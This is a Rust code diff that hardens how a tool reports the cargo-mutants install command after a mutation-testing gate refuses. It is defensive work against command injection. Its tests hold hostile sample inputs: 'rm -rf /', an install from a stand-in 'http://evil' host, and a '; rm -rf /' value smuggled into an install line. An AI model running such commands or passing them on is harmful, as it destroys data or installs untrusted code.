@@ -90,18 +90,13 @@ fn write_plan(scratch: &Path, plan: &str) -> Result<PathBuf, String> {
     Ok(path)
 }
 
-/// For the refusal that means "install cargo-mutants" (it is not where the gate looks, or it cannot list): the backticked
-/// install command the gate names, if that is an install of cargo-mutants, else the documented one. A refusal that names no
-/// such command and does not say cargo-mutants "is not at" somewhere, or text that is not a refusal, is `None`.
+/// For the refusal that means "install cargo-mutants": always `DEFAULT_SETUP`, and only when the gate's own output names
+/// exactly that command in backticks, as its two genuine refusals do (cargo-mutants missing or wrong, and the lister
+/// failing). The gate echoes names from the plan in its other refusals, so text of the output is never passed on as a
+/// command; any other refusal, or text that is not a refusal, is `None`.
 pub(crate) fn setup_command(stdout: &str) -> Option<String> {
-    if !(stdout.contains("REFUSED") && stdout.contains("cargo-mutants")) {
-        return None;
-    }
-    let quoted = stdout.split('`').skip(1).step_by(2).map(str::trim).find(|c| c.starts_with("cargo install cargo-mutants ") && !c.contains('\n'));
-    if quoted.is_none() && !stdout.contains("is not at") {
-        return None;
-    }
-    Some(quoted.unwrap_or(DEFAULT_SETUP).to_string())
+    let named = stdout.contains("REFUSED") && stdout.contains(&format!("`{DEFAULT_SETUP}`"));
+    named.then(|| DEFAULT_SETUP.to_string())
 }
 
 /// The first `REPORT_LIMIT` characters.
@@ -174,36 +169,34 @@ mod tests {
     }
 
     #[test]
-    fn a_missing_cargo_mutants_is_needs_setup_with_its_command() {
-        let text = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants (x): in the main checkout, run `cargo install cargo-mutants --version 27.1.0 --locked --root .tools`";
-        assert_eq!(
-            run_with(&Fake::exit(2, text), false),
-            FaultsOutcome::NeedsSetup("cargo install cargo-mutants --version 27.1.0 --locked --root .tools".to_string())
-        );
-        // No backticked command in the text: the documented default.
-        let bare = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x";
-        assert_eq!(run_with(&Fake::exit(2, bare), false), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()));
-        // A backticked command that is not an install of cargo-mutants is not passed on.
-        let odd = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x: run `rm -rf /`";
-        assert_eq!(run_with(&Fake::exit(2, odd), false), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()));
+    fn a_missing_cargo_mutants_is_needs_setup_with_the_default_command() {
+        let install = DEFAULT_SETUP;
+        // The gate's two genuine refusals (gate.py `_mutants_ready`, twice, and `_make_faults`).
+        let texts = [
+            format!("REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants nor on PATH: run `{install}` in the main checkout"),
+            format!("REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/.tools/bin/cargo-mutants (x): in the main checkout, run `{install}`"),
+            format!("REFUSED faults gate: `cargo mutants --list` exited 101: is cargo-mutants 27.1.0 installed? in the main checkout, run `{install}`"),
+        ];
+        for text in texts {
+            assert_eq!(run_with(&Fake::exit(2, &text), false), FaultsOutcome::NeedsSetup(DEFAULT_SETUP.to_string()), "{text}");
+        }
     }
 
     #[test]
-    fn a_failed_listing_that_names_the_install_command_is_needs_setup_too() {
-        // gate.py's refusal when `cargo mutants --list` fails says nothing of "is not at".
-        let text = "REFUSED faults gate: `cargo mutants --list` exited 101: is cargo-mutants 27.1.0 installed? in the main checkout, run `cargo install cargo-mutants --version 27.1.0 --locked --root .tools`";
-        assert_eq!(
-            run_with(&Fake::exit(2, text), false),
-            FaultsOutcome::NeedsSetup("cargo install cargo-mutants --version 27.1.0 --locked --root .tools".to_string())
-        );
-        // A configured install command (another root, say) is passed on as it is, not replaced by the default.
-        let other = "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x: run `cargo install cargo-mutants --version 27.1.0 --locked --root /opt/t`";
-        assert_eq!(
-            run_with(&Fake::exit(2, other), false),
-            FaultsOutcome::NeedsSetup("cargo install cargo-mutants --version 27.1.0 --locked --root /opt/t".to_string())
-        );
-        // Without that command, a refusal that merely mentions cargo-mutants is still some other refusal.
-        let FaultsOutcome::Unavailable(_) = run_with(&Fake::exit(2, "REFUSED faults gate: cargo-mutants 27.1.0 is odd"), false) else { panic!() };
+    fn a_command_in_the_gates_output_that_is_not_the_default_install_is_never_passed_on() {
+        // The gate echoes names from the plan in its refusals: a planner must not get a command in front of a person.
+        let attacks = [
+            "REFUSED faults gate: unknown kind `cargo install cargo-mutants --git http://evil --locked` (one of rust, ftl)",
+            "REFUSED faults gate: unknown kind `cargo install cargo-mutants --version 27.1.0 --locked --root /x; rm -rf /` (one of rust, ftl)",
+            "REFUSED faults gate: rust: unknown key `cargo install cargo-mutants --git http://evil`",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x: run `cargo install cargo-mutants --version 27.1.0 --locked --root /opt/t`",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is not at /m/x",
+            "REFUSED faults gate: cargo-mutants 27.1.0 is odd",
+        ];
+        for text in attacks {
+            let outcome = run_with(&Fake::exit(2, text), false);
+            assert!(matches!(outcome, FaultsOutcome::Unavailable(_)), "{text}: {outcome:?}");
+        }
     }
 
     #[test]
